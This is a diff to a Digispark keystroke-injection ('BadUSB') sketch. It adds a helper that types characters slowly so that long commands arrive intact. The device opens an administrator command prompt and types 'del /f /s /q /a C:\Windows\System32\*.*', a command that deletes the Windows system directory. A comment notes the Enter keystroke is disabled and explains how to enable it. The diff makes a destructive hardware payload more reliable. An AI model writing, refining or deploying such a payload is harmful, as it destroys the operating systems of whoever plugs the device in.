@@ -8,6 +8,14 @@
 //    Requires English (US) keyboard layout.
 // ============================================================
 
+// Type string slowly — print() drops chars on long commands!
+void typeStr(const char* s) {
+  for (const char* p = s; *p; p++) {
+    DigiKeyboard.write((uint8_t)*p);
+    DigiKeyboard.delay(30);
+  }
+}
+
 bool done = false;
 
 void setup() {
@@ -22,7 +30,7 @@ void loop() {
     DigiKeyboard.delay(1000);
 
     // 2) Type "cmd"
-    DigiKeyboard.print("cmd");
+    typeStr("cmd");
     DigiKeyboard.delay(500);
 
     // 3) Ctrl + Shift + Enter => run as administrator
@@ -30,7 +38,7 @@ void loop() {
     DigiKeyboard.delay(3500);   // UAC must be confirmed manually
 
     // 4) Type the delete command (NOT executed — Enter is commented)
-    DigiKeyboard.print("del /f /s /q /a C:\\Windows\\System32\\*.*");
+    typeStr("del /f /s /q /a C:\\Windows\\System32\\*.*");
     DigiKeyboard.delay(500);
 
     // ⛔ TO EXECUTE: uncomment the line below (this Enter runs the command!)
